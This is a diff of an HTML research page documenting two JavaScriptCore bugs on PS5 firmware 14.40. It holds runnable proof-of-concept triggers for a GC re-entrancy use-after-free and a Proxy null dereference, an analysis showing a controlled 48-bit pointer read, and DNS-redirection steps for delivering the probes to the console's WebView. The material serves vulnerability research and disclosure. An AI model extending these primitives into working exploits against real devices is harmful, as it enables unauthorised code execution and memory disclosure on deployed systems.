@@ -1,31 +1,134 @@
 <!doctype html>
+<html lang="en">
+<head>
 <meta charset="utf-8">
-<title>PS5 14.40 — JSC bugs</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>PS5 14.40 — two live JSC bugs</title>
 <style>
-body{background:#111;color:#ccc;font:15px/1.7 monospace;padding:22px;max-width:820px}
-h1{color:#eee;font-size:18px;margin:4px 0 10px}
-a{display:block;color:#6cf;text-decoration:none;padding:12px 14px;margin:10px 0;
-  border:1px solid #243;border-radius:8px;background:#0d1418}
-a b{color:#eee;font-size:15px}
-a span{display:block;color:#789;font-size:13px;margin-top:5px}
-p{color:#667;font-size:13px}
+  :root{--bg:#0b0f12;--card:#111820;--line:#22313d;--text:#c9d4de;--dim:#6b7c8a;--acc:#61d1ff;--hot:#ff6b6b}
+  *{box-sizing:border-box}
+  body{margin:0;background:var(--bg);color:var(--text);font:15px/1.65 ui-monospace,SFMono-Regular,Menlo,monospace;padding:24px}
+  main{max-width:880px;margin:0 auto}
+  h1{font-size:20px;margin:0 0 4px;color:#fff;letter-spacing:.2px}
+  .sub{color:var(--dim);font-size:13px;margin:0 0 22px}
+  .card{background:var(--card);border:1px solid var(--line);border-radius:10px;padding:16px 18px;margin:16px 0}
+  .card h2{font-size:16px;margin:0 0 8px;color:#fff}
+  .tag{display:inline-block;font-size:11px;padding:2px 8px;border-radius:999px;border:1px solid var(--line);color:var(--acc);margin-left:8px;vertical-align:middle}
+  .tag.crash{color:var(--hot);border-color:#4a2a2a}
+  p{margin:8px 0}
+  code{background:#0a1015;border:1px solid #1a2630;border-radius:4px;padding:1px 5px;font-size:13px}
+  pre{background:#070c10;border:1px solid #1a2630;border-radius:8px;padding:12px 14px;overflow:auto;font-size:13px;line-height:1.5;margin:10px 0}
+  .expect{border-left:3px solid var(--acc);padding:6px 12px;background:#0d1419;margin:10px 0;font-size:13.5px}
+  .expect b{color:#fff}
+  .btn{display:block;text-decoration:none;margin-top:12px;padding:12px 14px;border-radius:8px;
+       border:1px solid #2a4658;background:#0e1b26;color:var(--acc)}
+  .btn b{color:#fff;font-size:14px}
+  .btn span{display:block;color:var(--dim);font-size:12.5px;margin-top:3px}
+  .btn:hover{background:#122433}
+  .warn{color:#ffb86b}
+  .small{font-size:12.5px;color:var(--dim)}
+  table{border-collapse:collapse;width:100%;font-size:13px;margin:8px 0}
+  td,th{border:1px solid var(--line);padding:6px 8px;text-align:left}
+  th{color:#fff;font-weight:600}
+  footer{color:var(--dim);font-size:12px;margin-top:26px}
 </style>
+</head>
+<body>
+<main>
 
-<h1>PS5 14.40 — two live JSC bugs (retail console tested)</h1>
-<p>Firmware 26.08-14.40.00 · WebKit 616.1.27.211.1 · JIT off.
-Press a probe. A page that dies = the bug fired.</p>
+<h1>PS5 14.40 — two live JSC bugs</h1>
+<p class="sub">firmware 26.08-14.40.00 · WebKit 616.1.27.211.1 · JIT off · tested on a retail PS5 through the User's Guide WebView</p>
 
-<a href="probes/p992.html"><b>Bug 2 — p992: ErrorInstance::computeErrorInfo GC re-entrancy (bug 267785)</b>
-<span>100 nested IIFEs with 1 MB displayName strings, then read error.stack.
-Expect: the log stops after <code>P992-ERRMADE</code> and the page dies.
-If you see <code>P992-STACK</code>, the fix is present.</span></a>
+<div class="card">
+  <h2>What this is</h2>
+  <p>Two JavaScriptCore memory-safety bugs that reproduce on a retail PS5 running firmware 14.40.
+  One is a null-deref crash; the other gives a <b>controlled 48-bit pointer dereference</b>.
+  This is not a jailbreak and not an exploit: the second bug still needs a heap address (a leak) to go further.</p>
+  <p class="small">Proof = the console beacons. Desktop/ASan/source analysis was used only to locate the sites.</p>
+</div>
 
-<a href="probes/p997.html"><b>Control — p997 (safe): same 100 MB rope, no .stack read</b>
-<span>Expect: <code>P997-STILL ALIVE</code> then <code>P997-DONE</code>. Proves the p992
-death is the bug and not memory exhaustion.</span></a>
+<div class="card">
+  <h2>Bug 1 — ErrorInstance::computeErrorInfo GC re-entrancy <span class="tag">live on 14.40</span></h2>
+  <p>Upstream bug 267785, fix <code>00592216a6</code> (2024-03-16). <code>ErrorInstance::computeErrorInfo()</code>
+  materialises <code>error.stack</code> without a <code>DeferGC</code> guard: building the stack string allocates,
+  GC re-enters the same ErrorInstance mid-materialisation, the rope is freed while still being resolved, and
+  <code>JSRopeString::resolveToBuffer</code> reads a dangling pointer.</p>
+<pre>const N = 100;
+const error = (new Function(
+  "return (function () { arguments.callee.displayName = 'a'.repeat(0x100000) + 'b'; ".repeat(N)
+  + "return new Error();" + " })();".repeat(N)))();
+error.stack;   // dies here</pre>
+  <p>Each frame gets a ~1 MB <code>displayName</code> → the stack string is a ~100 MB rope. The exact
+  <code>.repeat(N)</code> construction matters; hand-written nesting does not reproduce.</p>
+  <div class="expect"><b>Expect on 14.40:</b> <code>P992-START</code> → <code>P992-ERRMADE</code>, then the page
+  dies (no <code>P992-STACK</code>). If you see <code>P992-STACK len=…</code> the fix is present.</div>
+  <p><b>The interesting part — controlled pointer:</b> during local ASan triage the fault address followed the
+  string contents — bytes 8..13 of the 8-bit string become the 48-bit pointer read by
+  <code>resolveToBuffer</code>:</p>
+  <table>
+    <tr><th>string content</th><th>fault address</th></tr>
+    <tr><td><code>'a' * N</code></td><td><code>0x616161616161</code></td></tr>
+    <tr><td><code>'ab' * N</code></td><td><code>0x626162616261</code></td></tr>
+    <tr><td>ASCII ramp <code>0x40 + i&amp;0x3f</code></td><td><code>0x4d4c4b4a4948</code> (chars 8..13 = H..M)</td></tr>
+    <tr><td><code>u8[8..13] = 00 00 b0 01 10 00</code></td><td><code>0x001001b00000</code></td></tr>
+  </table>
+  <p class="small">So <code>resolveToBuffer</code> copies from an attacker-chosen 48-bit address into the stack
+  string — arbitrary read <b>if</b> the address is mapped. We tried the 10 Kraken heap-chunk addresses and ten
+  in-window guesses; all died on 14.40 (different heap layout). Any 14.40 heap pointer / chunk address is the
+  missing piece.</p>
+  <a class="btn" href="probes/p992.html"><b>Run Bug 1 &gt; p992</b>
+    <span>Expect the log to stop after P992-ERRMADE and the page to die.</span></a>
+  <a class="btn" href="probes/p997.html"><b>Run control &gt; p997 (safe)</b>
+    <span>Same 100 MB rope, no .stack read. Expect P997-STILL ALIVE → P997-DONE.
+    Proves the p992 death is the bug, not memory exhaustion.</span></a>
+</div>
 
-<a href="probes/p994.html"><b>Bug 1 — p994: Proxy handler-traps-cache null deref (bug 323085)</b>
-<span>Poly-proto handler, prototype set to null after warm-up, then proxy.foo.
-Expect: page dies right after <code>P994-START</code>.</span></a>
+<div class="card">
+  <h2>Bug 2 — Proxy handler-traps-cache null deref <span class="tag crash">crash only</span><span class="tag">live on 14.40</span></h2>
+  <p>Upstream bug 323085, fix <code>731652af</code> (2026-09-01). <code>ProxyObject::getHandlerTrap</code> →
+  <code>isHandlerTrapsCacheValid()</code> lacks the <code>hasMonoProto()</code> precondition and does
+  <code>asObject(handler-&gt;getPrototypeDirect())-&gt;structureID()</code>. A poly-proto handler keeps its
+  StructureID when its prototype is set to <code>null</code>, so the cache check dereferences
+  <code>asObject(jsNull)</code> (address <code>0x2</code>).</p>
+<pre>function makePolyProtoObject() {
+    function foo() { class C { constructor() { this._field = 42; } } return new C; }
+    for (let i = 0; i &lt; 15; ++i) foo();   // poly-proto
+    return foo();
+}
+const handler = makePolyProtoObject();
+Object.setPrototypeOf(handler, Object.prototype);
+handler.get = (t, k) =&gt; "got " + k;
+const proxy = new Proxy({}, handler);
+proxy.foo;                                   // fills the traps cache
+Object.setPrototypeOf(handler, null);        // prototype now null
+proxy.foo;                                   // asObject(jsNull) -&gt; SEGV at 0x2</pre>
+  <div class="expect"><b>Expect on 14.40:</b> the page dies right after <code>P994-START</code> (no
+  <code>P994-AFTER</code>).</div>
+  <p class="small">Crash-only: fixed low address, no way to map memory there from JS. Its value is a liveness
+  oracle — 14.40 does not include the September 2026 JSC fixes.</p>
+  <a class="btn" href="probes/p994.html"><b>Run Bug 2 &gt; p994</b>
+    <span>Expect the page to die immediately after P994-START.</span></a>
+</div>
 
-<p>Beacons are printed in the server console as <code>/beacon/P...</code> lines.</p>
+<div class="card">
+  <h2>How to use this page</h2>
+  <p>This page is served by <code>serve.py</code> over HTTPS on your LAN, and it answers DNS for
+  <code>manuals.playstation.net</code>. On the PS5: network settings → DNS manual → primary = the PC's IP,
+  secondary <code>0.0.0.0</code>; then open <b>User's Guide</b> and accept the certificate prompt.
+  The server console prints <code>/beacon/P...</code> lines.</p>
+  <table>
+    <tr><th>probe</th><th>14.40 (unpatched)</th><th>if the fix is present</th></tr>
+    <tr><td>p992 error.stack</td><td>dies after ERRMADE</td><td>P992-STACK len=…</td></tr>
+    <tr><td>p997 control</td><td>STILL ALIVE / DONE</td><td>same</td></tr>
+    <tr><td>p994 proxy</td><td>dies after START</td><td>P994-AFTER no crash</td></tr>
+  </table>
+  <p class="small warn">"Not enough free system memory" on the PS5 is the generic WebContent-crash banner, not an
+  OOM indication for these tiny probes — the p997 control covers that.</p>
+  <p class="small">Restore the PS5's DNS to Automatic when done.</p>
+</div>
+
+<footer>references: WebKit bug 323085 / fix 731652af · bug 267785 / fix 00592216a6 · detailed guide in GUIDE.md</footer>
+
+</main>
+</body>
+</html>
